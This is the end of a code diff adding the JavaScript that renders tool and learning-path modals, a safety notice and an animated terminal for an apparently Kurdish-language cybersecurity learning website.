+    <div class="m-block"><h3 class="m-title"><span class="n">01</span> چۆن کار دەکات؟</h3>
+      <ol class="steps">${t.how.map(x=>`<li>${esc(x)}</li>`).join("")}</ol>
+    </div>
+    <div class="m-block"><h3 class="m-title"><span class="n">02</span> کۆماندەکان (${t.commands.length})</h3>
+      ${t.commands.map((c,i)=>`
+        <div class="cmd-block">
+          <div class="cmd-head"><span class="cmd-label">${esc(c.label)}</span>
+            <button class="copy-btn" type="button" data-copy="${i}">کۆپی</button></div>
+          <pre class="cmd-code"><code>${esc(c.code)}</code></pre>
+          ${c.note?`<p class="cmd-note">${esc(c.note)}</p>`:""}
+        </div>`).join("")}
+    </div>
+    <div class="m-grid">
+      <div class="m-card"><h4>سوودەکان</h4><ul class="list">${t.benefits.map(b=>`<li>${esc(b)}</li>`).join("")}</ul></div>
+      <div class="m-card warn"><h4>ئاگاداری و بەرگری</h4><ul class="list warn">${t.notes.map(n=>`<li>${esc(n)}</li>`).join("")}</ul></div>
+    </div>
+    <div class="m-safety">تەنها لەسەر سیستەمی خۆت، تاقیگەی مۆڵەتپێدراو، یان بە مۆڵەتی ڕوون تاقی بکەرەوە.</div>`;
+  bindCopy(t);modal.showModal();modalBody.scrollTop=0;
+}
+function openStep(i){
+  const p=PATH_STEPS[i];if(!p)return;
+  modalTitle.textContent="nexus ~ path/"+p.num+" --details";
+  modalBody.innerHTML=`
+    <span class="cat-line">LEARNING PATH // STEP ${esc(p.num)}</span>
+    <h2 style="direction:ltr;text-align:left;margin:6px 0 2px;font-family:var(--mono);font-size:clamp(22px,4vw,28px)">${esc(p.title)}</h2>
+    <p class="modal-desc">${esc(p.intro)}</p>
+    <div class="m-block"><h3 class="m-title"><span class="n">01</span> لەم هەنگاوەدا چی فێر دەبی</h3>
+      <ul class="list">${p.points.map(x=>`<li>${esc(x)}</li>`).join("")}</ul></div>
+    <div class="m-block"><h3 class="m-title"><span class="n">02</span> ئامرازە پەیوەندیدارەکان</h3>
+      <div>${p.tools.map(id=>{const t=TOOLS.find(x=>x.id===id);return t?`<button class="tool-jump" type="button" data-open="${esc(id)}">${esc(t.name)} →</button>`:"";}).join("")}</div>
+    </div>
+    <div class="m-safety">تەنها لەسەر سیستەمی خۆت، تاقیگەی مۆڵەتپێدراو، یان بە مۆڵەتی ڕوون تاقی بکەرەوە.</div>`;
+  bindCopy(null);modal.showModal();modalBody.scrollTop=0;
+}
+grid.addEventListener("click",e=>{const el=e.target.closest("[data-open]");if(el)openTool(el.dataset.open);});
+grid.addEventListener("keydown",e=>{if(e.key!=="Enter"&&e.key!==" ")return;const el=e.target.closest("[data-open]");if(el&&e.target.classList.contains("card")){e.preventDefault();openTool(el.dataset.open);}});
+pathGrid.addEventListener("click",e=>{const c=e.target.closest("[data-step]");if(c)openStep(Number(c.dataset.step));});
+modalBody.addEventListener("click",e=>{const j=e.target.closest("[data-open]");if(j)openTool(j.dataset.open);});
+modalClose.addEventListener("click",()=>modal.close());
+modal.addEventListener("click",e=>{if(e.target===modal)modal.close();});
+
+(function reveal(){
+  const els=$$(".reveal");
+  if(reduceMotion||!("IntersectionObserver" in window)){els.forEach(el=>el.classList.add("in"));return;}
+  const io=new IntersectionObserver((es)=>{
+    es.forEach(e=>{if(e.isIntersecting){e.target.classList.add("in");io.unobserve(e.target);}});
+  },{threshold:.12});
+  els.forEach((el,i)=>{el.style.transitionDelay=(i%6)*40+"ms";io.observe(el);});
+})();
+
+(function heroTerminal(){
+  const body=$("#term-lines");if(!body)return;
+  const session=[
+    {c:"whoami",o:"cyber-nexus"},
+    {c:"cat mission.txt",o:"فێربوونی سایبەر سکیوریتی — بەرپرسیارانە، بە کوردی."},
+    {c:"ls ./tools",o:"nmap  wireshark  tcpdump  netcat  curl  zap  ..."},
+    {c:"echo $COUNT",o:"tools="+TOOLS.length+"  commands="+TOTAL_COMMANDS},
+    {c:"sudo ./start --learning",o:"[OK] mode: defensive learning — [READY] بەخێربێی ✦"}
+  ];
+  if(reduceMotion){
+    body.innerHTML=session.map(s=>`<div class="term-line"><span class="t-prompt">nexus@terminal:~$ </span><span class="t-cmd">${esc(s.c)}</span></div><div class="term-line t-out">${esc(s.o)}</div>`).join("")+`<div class="term-line"><span class="t-prompt">nexus@terminal:~$ </span><span class="t-cursor"></span></div>`;
+    return;
+  }
+  const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+  async function run(){
+    for(const item of session){
+      const line=document.createElement("div");line.className="term-line";
+      const prompt=document.createElement("span");prompt.className="t-prompt";prompt.textContent="nexus@terminal:~$ ";
+      const cmd=document.createElement("span");cmd.className="t-cmd";
+      line.appendChild(prompt);line.appendChild(cmd);body.appendChild(line);
+      for(const ch of item.c){cmd.textContent+=ch;await sleep(28);}
+      await sleep(180);
+      const out=document.createElement("div");out.className="term-line t-out";out.textContent=item.o;
+      body.appendChild(out);await sleep(260);
+    }
+    const last=document.createElement("div");last.className="term-line";
+    last.innerHTML='<span class="t-prompt">nexus@terminal:~$ </span><span class="t-cursor"></span>';
+    body.appendChild(last);
+  }
+  run();
+})();
+</script>
+</body>
+</html>
